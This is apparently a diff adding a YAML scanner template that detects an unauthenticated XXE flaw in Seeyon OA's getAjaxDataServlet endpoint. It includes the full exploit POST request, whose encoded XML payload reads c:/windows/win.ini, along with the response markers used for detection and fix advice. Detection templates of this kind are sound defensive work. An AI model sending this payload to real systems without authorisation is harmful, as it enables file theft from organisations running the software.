@@ -1,0 +1,77 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0384
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /seeyon/m-signature/RunSignature/run/getAjaxDataServlet
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: S=ajaxColManager&M=colDelLock&imgvalue=lr7V9+0XCEhZ5KUijesavRASMmpz%2FJcFgNqW4G2x63IPfOy%3DYudDQ1bnHT8BLtwokmb%2Fk&signwidth=4.0&signheight=4.0&xmlValue=%3C%3Fxml+version%3D%221.0%22%3F%3E%0D%0A%3C%21DOCTYPE+foo+%5B%0D%0A++%3C%21ELEMENT+foo+ANY+%3E%0D%0A++%3C%21ENTITY+xxe+SYSTEM+%22file%3A%2F%2F%2Fc%3A%2Fwindows%2Fwin.ini%22+%3E%0D%0A%5D%3E%0D%0A%3CSignature%3E%3CField%3E%3Ca+Index%3D%22ProtectItem%22%3Etrue%3C%2Fa%3E%3Cb+Index%3D%22Caption%22%3Ecaption%3C%2Fb%3E%3Cc+Index%3D%22ID%22%3Eid%3C%2Fc%3E%3Cd+Index%3D%22VALUE%22%3E%26xxe%3B%3C%2Fd%3E%3C%2FField%3E%3C%2FSignature%3E
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      for 16-bit app support
+      [fonts]
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-611
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - seeyon
+Tags:
+  - info-leak
+  - xxe
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 致远OA_getAjaxDataServlet接口存在任XXE漏洞
+    Description: |-
+      致远互联-OA getAjaxDataServlet 接口处存在XML实体注入漏洞，未经身份认证的攻击者可以利用此漏洞读取系统内部敏感文件，获取敏感信息，使系统处于极不安全的状态。
+      外部实体指向 `file://`，响应出现 `for 16-bit app support`、`[fonts]`（Windows win.ini 段标记）即判定（同任意文件读取）。
+      【副作用】只读取本地文件，不写文件、不外连。
+      解析器禁用外部实体时不命中。
+    Solution: '解析 XML 时禁用外部实体与 DTD（Java: `setFeature("http://apache.org/xml/features/disallow-doctype-decl", true)`；Python: 用 `defusedxml`）；升级受影响的 XML 解析库。'
+    AffectedProducts: 指纹：app="致远互联-OA"
+  en:
+    Name: Seeyon OA getAjaxDataServlet Interface XXE
+    Description: |-
+      An XML entity injection vulnerability exists at the getAjaxDataServlet interface of Seeyon-OA; an unauthenticated attacker can exploit this vulnerability to read sensitive internal system files and obtain sensitive information, leaving the system in an extremely insecure state.
+      The external entity points to `file://`; it is judged when the response contains `for 16-bit app support` and `[fonts]` (Windows win.ini section markers) (same as arbitrary file read).
+      [Side effects] Only reads local files; does not write files or make outbound connections.
+      No match when the parser disables external entities.
+    Solution: 'Disable external entities and DTDs when parsing XML (Java: `setFeature("http://apache.org/xml/features/disallow-doctype-decl", true)`; Python: use `defusedxml`); upgrade affected XML parsing libraries.'
+    AffectedProducts: 'Fingerprint: app="致远互联-OA"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
